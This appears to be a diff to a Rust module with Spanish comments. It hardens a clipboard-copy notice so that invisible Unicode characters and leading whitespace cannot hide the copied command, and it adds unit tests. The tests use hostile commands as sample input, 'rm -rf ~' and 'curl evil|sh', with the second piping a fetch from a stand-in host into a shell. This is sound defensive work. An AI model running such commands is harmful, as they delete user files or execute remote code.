@@ -51,31 +51,38 @@ impl Notice {
 /// Cuántos caracteres del texto copiado enseña el aviso.
 const VISTA_MAX: usize = 40;
 
-/// Los de formato que `char::is_control` deja pasar y que reordenarían o esconderían el resto del aviso: los de
-/// dirección (un RLO sin cerrar), los de ancho cero y el BOM.
+/// Los de formato que `char::is_control` deja pasar y que reordenarían, partirían o esconderían el resto del aviso:
+/// los de dirección (un RLO sin cerrar, la marca árabe), los separadores de línea y párrafo, los de ancho cero y el BOM.
 fn es_invisible(c: char) -> bool {
     matches!(
         c,
-        '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2060}'..='\u{2069}' | '\u{FEFF}'
+        '\u{061C}'
+            | '\u{200B}'..='\u{200F}'
+            | '\u{2028}'..='\u{202E}'
+            | '\u{2060}'..='\u{2069}'
+            | '\u{FEFF}'
     )
 }
 
 /// Lo que el aviso enseña de un texto que un programa copió: su primera línea que dice algo (sin controles ni
-/// invisibles, el tabulador como espacio), cortada a `VISTA_MAX` con «…», y cuántas líneas trae si son más de una.
+/// invisibles, el tabulador como espacio, sin los espacios del principio), cortada a `VISTA_MAX` con «…», y cuántas
+/// líneas trae si son más de una. Si ninguna dice algo, solo cuántas líneas trae.
 pub fn vista_de_copia(texto: &str, lang: &str) -> String {
-    // Una línea puede ser de megas: basta con saber si pasa de `VISTA_MAX`.
+    // Los espacios del principio se quitan antes del corte, para que no escondan el comando. Una línea puede ser de
+    // megas: basta con saber si pasa de `VISTA_MAX`.
     let limpia = |linea: &str| -> Vec<char> {
         linea
             .chars()
             .map(|c| if c == '\t' { ' ' } else { c })
             .filter(|&c| !c.is_control() && !es_invisible(c))
+            .skip_while(|c| c.is_whitespace())
             .take(VISTA_MAX + 1)
             .collect()
     };
     let primera = texto
         .lines()
         .map(limpia)
-        .find(|l| l.iter().any(|c| !c.is_whitespace()))
+        .find(|l| !l.is_empty())
         .unwrap_or_default();
     let mut vista: String = primera.iter().take(VISTA_MAX).collect();
     if primera.len() > VISTA_MAX {
@@ -83,7 +90,9 @@ pub fn vista_de_copia(texto: &str, lang: &str) -> String {
     }
     let lineas = texto.lines().count();
     if lineas > 1 {
-        vista.push(' ');
+        if !vista.is_empty() {
+            vista.push(' ');
+        }
         vista.push_str(&t(lang, "copia-lineas").replace("{n}", &lineas.to_string()));
     }
     vista
@@ -138,6 +147,8 @@ mod tests {
             vista_de_copia("\u{FEFF}x\u{200B}y\u{200F}z\u{2066}w\u{2069}", "es"),
             "xyzw"
         );
+        // Los separadores de línea y párrafo podrían partir el aviso; la marca árabe es de dirección.
+        assert_eq!(vista_de_copia("a\u{2028}b\u{2029}c\u{061C}d", "es"), "abcd");
         // El tabulador es un espacio, no se pierde.
         assert_eq!(vista_de_copia("a\tb", "es"), "a b");
     }
@@ -151,6 +162,24 @@ mod tests {
             vista_de_copia("  \n\x1b\u{202E}\nrm", "es"),
             "rm (3 líneas)"
         );
+        // Los espacios del principio no cuentan para el corte: no esconden el comando.
+        let espacios = " ".repeat(50);
+        assert_eq!(
+            vista_de_copia(&format!("{espacios}rm -rf ~"), "es"),
+            "rm -rf ~"
+        );
+        assert_eq!(
+            vista_de_copia(&format!("{espacios}curl evil|sh\necho hi"), "es"),
+            "curl evil|sh (2 líneas)"
+        );
+        assert_eq!(vista_de_copia(&format!("{}x", "\t".repeat(50)), "es"), "x");
+    }
+
+    #[test]
+    fn the_copy_view_of_blank_text_is_only_the_count() {
+        assert_eq!(vista_de_copia("\n\n", "es"), "(2 líneas)");
+        assert_eq!(vista_de_copia("   ", "es"), "");
+        assert_eq!(vista_de_copia("", "es"), "");
     }
 
     #[test]
